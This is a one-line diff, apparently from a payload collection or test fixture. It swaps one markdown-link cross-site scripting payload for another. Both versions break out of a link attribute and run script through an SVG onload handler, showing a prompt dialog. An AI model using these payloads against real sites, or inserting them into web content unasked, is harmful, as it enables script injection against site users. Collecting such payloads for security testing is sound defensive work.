@@ -1,1 +1,1 @@
-[XSS]("><svg/onload=prompt(document.domain)>)
+[XSS]("><svg/onload=prompt("Hello")>)
